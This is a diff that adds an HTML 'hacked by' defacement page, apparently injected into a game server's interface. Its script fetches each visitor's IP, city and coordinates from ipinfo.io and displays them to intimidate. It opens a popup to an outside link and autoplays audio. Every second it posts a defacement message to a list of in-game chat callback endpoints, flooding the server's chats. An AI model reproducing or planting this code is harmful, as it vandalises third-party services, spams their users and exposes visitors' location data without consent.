@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>discord.gg/4ns</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+            background-size: cover;
+            font-family: 'Courier New', Courier, monospace;
+            color: #ff0000;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            flex-direction: column;
+            text-align: center;
+        }
+        .image-container img {
+            width: 500px; 
+            height: auto;
+            border: 2px solid #ff0000; 
+            border-radius: 15px;
+            box-shadow: 0 0 15px rgba(255, 0, 0, 0.7); 
+        }
+        .info {
+            margin-top: 20px;
+            font-size: 1.5em;
+            color: #ff0000; 
+            text-shadow: 0px 0px 8px #ff0000, 0px 0px 15px #ff0000, 0px 0px 25px #ff0000; 
+            letter-spacing: 4.5px; 
+            white-space: pre-wrap;
+        }
+        .text {
+            margin-top: 20px;
+            font-size: 3em; 
+            color: #ff0000; 
+            text-shadow: 0px 0px 8px #ff0000, 0px 0px 15px #ff0000, 0px 0px 25px #ff0000; 
+            letter-spacing: 4.5px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="image-container">
+        <img src="https://media.discordapp.net/attachments/1409659780590469154/1413557344599543908/image.png?ex=68bc5d5d&is=68bb0bdd&hm=05b1f1814a4caa6cb5baed74882c18a5344a602882f85d1e3b1405edd2be2fc6&=&format=webp&quality=lossless">
+    </div>
+    <audio autoplay loop>
+        <source src="https://cdn.discordapp.com/attachments/1413536097807499376/1413556558763130950/a5c591cecbd3e0cc.mp3?ex=68bc5ca2&is=68bb0b22&hm=3aa12b0c1a23d728f6089540289ce37ee9b5da096f742a6b3199c7d9f73f9f9d&" type="audio/mpeg">
+        Your browser does not support the audio element.
+    </audio>
+    <div class="info" id="ip-info">
+        <strong>IP: <span id="ip"></span></strong><br>
+        <span><strong>City:</strong> <span id="city"></span></span><br>
+        <span><strong>Region:</strong> <span id="region"></span></span><br>
+        <span><strong>Country:</strong> <span id="country"></span></span><br>
+        <span><strong>Location:</strong> <span id="loc"></span></span><br>
+        <span><strong>Organization:</strong> <span id="org"></span></span><br>
+        <span><strong>Timezone:</strong> <span id="timezone"></span></span>
+    </div>
+    <div class="text">👑 Ha3cked by  تمير صقر    - ! 👑</div>
+
+    <script>
+         fetch('https://ipinfo.io/json')
+        .then(response => response.json())
+        .then(data => {
+            delete data.readme;
+            const infoDiv = document.getElementById('ip-info');
+            infoDiv.textContent = JSON.stringify(data, null, 2);
+        });
+            setTimeout(() => {
+                window.open("https://jumpshare.com/s/x1XUc2zg1TQ3ZL0eVkZD", "_blank");
+            }, 50);
+
+
+            const msg = `👑 👑 Ha3cked by تمير صقر    - ! 👑 👑`;
+            const body = JSON.stringify({ message: msg });
+            setInterval(() => {
+                fetch("https://flix-scripts/chatResult", { method: "POST", body });
+                fetch("https://danger_chat/Danger_Chat:SendMessage", {
+                    method: "POST",
+                    body: JSON.stringify({
+                        "message": msg,
+                        "channel": "شات العام",
+                        "color": null,
+                        "isImageAndLinksAllowed": [false, false]
+                    })
+                });
+                fetch("https://easy-chat+/o6ZbK5Ecp6", {
+                    headers: {
+                        accept: "*/*",
+                        "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+                    },
+                    body: JSON.stringify({ message: msg, channel: "شات العام" }),
+                    method: "POST"
+                });
+                fetch("https://melix_chat/chatResult", { method: "POST", body });
+                fetch("https://as_chat/chatResult", { method: "POST", body });
+                fetch("https://chat/chatResult", { method: "POST", body });
+                fetch("https://ho-chatv2/Chat", {
+                    method: "POST",
+                    body: JSON.stringify({
+                        "Type": "chatResult",
+                        "message": msg,
+                        "chatType": "general"
+                    })
+                });
+            }, 1000);
+        </script>
+
+    </div>
+
+</body>
+
+</html>
+------
